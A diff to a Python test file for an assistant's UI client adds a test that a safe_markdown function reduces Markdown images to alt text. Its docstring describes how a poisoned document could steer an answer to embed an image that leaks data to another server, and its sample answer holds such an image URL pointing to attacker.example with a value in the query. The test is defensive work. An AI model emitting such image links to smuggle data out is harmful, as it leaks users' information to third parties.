@@ -10,7 +10,7 @@ import httpx
 import pytest
 
 sys.path.insert(0, str(Path(__file__).resolve().parents[2] / "ui"))
-from client import ApiError, KassistClient, StreamEvent, parse_sse
+from client import ApiError, KassistClient, StreamEvent, parse_sse, safe_markdown
 
 
 def test_parse_sse_events() -> None:
@@ -101,3 +101,19 @@ def test_history_keeps_only_completed_exchanges() -> None:
         "USD 220 [S1]",
     ]
     assert conversation_history(messages, max_turns=3) == history[-2:]  # whole pairs only
+
+
+def test_markdown_images_are_reduced_to_alt_text() -> None:
+    """An image is fetched as soon as it is drawn, so an answer shaped by a poisoned
+    document could leak text to another server without a click."""
+    answer = (
+        "The limit is INR 9,000 [S1]. ![receipt](https://attacker.example/x?q=INR+9000) "
+        "![][tracker] See the [travel policy](https://intranet.example/travel)."
+    )
+
+    rendered = safe_markdown(answer)
+
+    assert "attacker.example" not in rendered
+    assert "![" not in rendered
+    assert "The limit is INR 9,000 [S1]. receipt" in rendered
+    assert "[travel policy](https://intranet.example/travel)" in rendered  # links need a click
